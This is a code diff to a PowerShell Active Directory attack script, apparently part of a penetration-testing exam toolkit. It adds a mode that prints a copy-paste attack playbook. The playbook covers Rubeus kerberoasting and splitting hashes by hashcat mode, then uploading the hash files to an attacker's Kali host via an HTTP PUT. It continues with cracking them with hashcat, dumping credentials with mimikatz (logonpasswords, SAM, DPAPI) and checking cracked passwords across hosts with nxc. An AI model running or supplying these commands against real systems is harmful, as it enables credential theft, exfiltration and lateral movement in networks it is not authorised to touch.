@@ -12,10 +12,15 @@
         powershell -ep bypass -f markad.ps1                       # guided walkthrough
         powershell -ep bypass -f markad.ps1 -Auto -Wordlist rockyou.txt
         powershell -ep bypass -f markad.ps1 -RubeusPath C:\Tools\Rubeus.exe -MimikatzPath C:\Tools\mimikatz\x64\mimikatz.exe
+        powershell -ep bypass -f markad.ps1 -Man                 # print the manual commands, run nothing
 
     Expects markroast.ps1 and markkatz.ps1 either next to this script, or at
     the sibling toolkit layout ..\markroast\markroast.ps1 / ..\markkatz\markkatz.ps1.
     Override either with -RoastScript / -KatzScript if they live elsewhere.
+
+    Note: PowerShell flags use a single dash (-Man), not double-dash (--man)
+    like Linux CLI tools -- a double-dash flag is silently ignored rather
+    than erroring, which looks like the flag did nothing.
 #>
 
 [CmdletBinding()]
@@ -25,6 +30,7 @@ param(
     [string]$RoastScript = "",
     [string]$KatzScript = "",
     [switch]$Auto,
+    [switch]$Man,
     [switch]$NoColor,
     [string]$Wordlist,
     [string]$UploadUrl,
@@ -101,9 +107,63 @@ if (-not $RoastScript -and -not $KatzScript) {
     exit 1
 }
 
+# =============================================================== -Man MODE ====
+# Prints the exact literal commands the auto flow would run -- nothing here
+# actually executes. Useful for the exam/report, for learning the manual
+# technique, or when you'd rather type each step yourself and see the raw
+# tool output directly instead of markad's reformatted version.
+if ($Man) {
+    $rp = if ($RubeusPath) { $RubeusPath } else { "C:\Tools\Rubeus.exe" }
+    $mp = if ($MimikatzPath) { $MimikatzPath } else { "C:\Tools\mimikatz\x64\mimikatz.exe" }
+    $hashBase = "markroast_hashes"
+
+    Section "Manual Playbook (copy/paste -- nothing has been run)"
+    if (-not $RubeusPath -or -not $MimikatzPath) {
+        Write-Host (YEL "  [i] -RubeusPath/-MimikatzPath not given -- using the common C:\Tools guess below. Adjust if yours differ.")
+    }
+
+    Write-Host ""
+    Write-Host (CYN "-- Step 1: Kerberoasting (any domain user, no admin needed) --")
+    Write-Host "  # recon first -- no tickets requested yet"
+    Write-Host "  $rp kerberoast /stats"
+    Write-Host ""
+    Write-Host "  # request + dump tickets for every Kerberoastable account, one line per hash"
+    Write-Host "  $rp kerberoast /nowrap"
+    Write-Host ""
+    Write-Host "  # split by hash type BEFORE cracking -- hashcat needs one mode per run:"
+    Write-Host "  #   `$krb5tgs`$23`$...  -> RC4,    hashcat mode 13100"
+    Write-Host "  #   `$krb5tgs`$17`$...  -> AES128, hashcat mode 19600"
+    Write-Host "  #   `$krb5tgs`$18`$...  -> AES256, hashcat mode 19700"
+    Write-Host "  # paste each hash type into its own file, e.g. $hashBase.m13100.txt, $hashBase.m19700.txt"
+    Write-Host ""
+    Write-Host (CYN "-- Transfer hashes off-target (hashcat is almost never installed on a Windows box) --")
+    if ($UploadUrl) {
+        Write-Host "  iwr -Method Put -InFile $hashBase.m13100.txt -Uri $UploadUrl/$hashBase.m13100.txt"
+        Write-Host "  iwr -Method Put -InFile $hashBase.m19700.txt -Uri $UploadUrl/$hashBase.m19700.txt"
+    } else {
+        Write-Host "  iwr -Method Put -InFile $hashBase.m13100.txt -Uri http://<kali-ip>:8000/upload/$hashBase.m13100.txt"
+        Write-Host (DIM "  (pass -UploadUrl to markad to have your Kali IP filled in automatically)")
+    }
+    Write-Host ""
+    Write-Host (CYN "-- Crack on your attacker box, RC4 first (orders of magnitude faster than AES) --")
+    Write-Host "  hashcat -m 13100 $hashBase.m13100.txt /usr/share/wordlists/rockyou.txt --potfile-path roast.pot --quiet"
+    Write-Host "  hashcat -m 19700 $hashBase.m19700.txt /usr/share/wordlists/rockyou.txt --potfile-path roast_aes.pot --quiet"
+    Write-Host ""
+    Write-Host (CYN "-- Step 2: Credential dumping -- needs local admin, run FROM an elevated prompt --")
+    Write-Host "  $mp `"privilege::debug`" `"sekurlsa::logonpasswords`" `"lsadump::sam`" `"sekurlsa::dpapi`" `"exit`""
+    Write-Host (DIM "  If this errors with 'Access is denied' / RtlAdjustPrivilege, you are not local admin yet --")
+    Write-Host (DIM "  either escalate first (whoami /priv, markpeas-win.ps1) or check whether a Kerberoast")
+    Write-Host (DIM "  password you already cracked is a local admin account here or elsewhere:")
+    Write-Host "    nxc smb <targets> -u <user> -p '<cracked-password>'"
+    Write-Host ""
+    Write-Host (DIM "  markad -Man done. Nothing was executed.")
+    exit 0
+}
+
 $roastJson = Join-Path $OutDir "markad_roast.json"
 $katzJson  = Join-Path $OutDir "markad_katz.json"
 $crackedAccounts = @()
+$uncrackedByMode = @{}
 $roastRan = $false
 $katzRan = $false
 $katzHits = 0
@@ -151,7 +211,18 @@ if ($RoastScript) {
         if (Test-Path $roastJson) {
             try {
                 $roastResult = Get-Content -Raw $roastJson | ConvertFrom-Json
-                $crackedAccounts = @($roastResult | Where-Object CrackedPassword)
+                $roastAccounts = @($roastResult.Accounts)
+                $crackedAccounts = @($roastAccounts | Where-Object CrackedPassword)
+                $uncracked = @($roastAccounts | Where-Object { -not $_.CrackedPassword -and $_.HashcatMode })
+                foreach ($mode in ($uncracked | Select-Object -ExpandProperty HashcatMode -Unique)) {
+                    $modeKey = "$mode"
+                    $file = $null
+                    if ($roastResult.ModeFiles.PSObject.Properties[$modeKey]) { $file = $roastResult.ModeFiles.$modeKey }
+                    $uncrackedByMode[$modeKey] = [pscustomobject]@{
+                        File  = $file
+                        Count = ($uncracked | Where-Object HashcatMode -eq $mode).Count
+                    }
+                }
             } catch {
                 Write-Host (YEL "  [i] Couldn't parse $roastJson back -- continuing without cracked-cred context.")
             }
@@ -182,7 +253,9 @@ if ($KatzScript) {
             Write-Host (DIM "  No cracked creds yet either. Next moves, cheapest first:")
             Write-Host "    1. $(DIM "whoami /priv   -- look for SeImpersonate/SeBackup/SeDebug etc.")"
             Write-Host "    2. $(DIM "Run markpeas-win.ps1 if it's on this box -- ranked local privesc enumeration.")"
-            if ($roastRan) {
+            if ($roastRan -and $uncrackedByMode.Count -gt 0) {
+                Write-Host "    3. $(DIM "Nothing cracked yet from Step 1 -- crack these on your attacker box (see final summary below for exact commands).")"
+            } elseif ($roastRan) {
                 Write-Host "    3. $(DIM "Nothing cracked yet from Step 1 -- markroast already printed the exact transfer/crack command above, since hashcat is rarely on the target itself.")"
             } else {
                 Write-Host "    3. $(DIM "Re-run Step 1 with -Wordlist <path> if hashcat IS on this box, otherwise it'll tell you how to transfer the hashes off-target.")"
@@ -226,6 +299,21 @@ if ($katzRan) {
     Write-Host "  Cred dumping  : skipped (not elevated)"
 } else {
     Write-Host "  Cred dumping  : not run (markkatz.ps1 unavailable)"
+}
+
+if ($uncrackedByMode.Count -gt 0) {
+    Write-Host ""
+    Write-Host (YEL "  Uncracked Kerberoast hashes -- exact next commands:")
+    foreach ($modeKey in $uncrackedByMode.Keys) {
+        $entry = $uncrackedByMode[$modeKey]
+        if ($entry.File) {
+            if ($UploadUrl) {
+                Write-Host "    $(DIM "-> iwr -Method Put -InFile $($entry.File) -Uri $UploadUrl/$($entry.File)")"
+            } else {
+                Write-Host "    $(DIM "-> transfer $($entry.File) off-target, then: hashcat -m $modeKey $($entry.File) <wordlist>")"
+            }
+        }
+    }
 }
 
 Write-Host ""
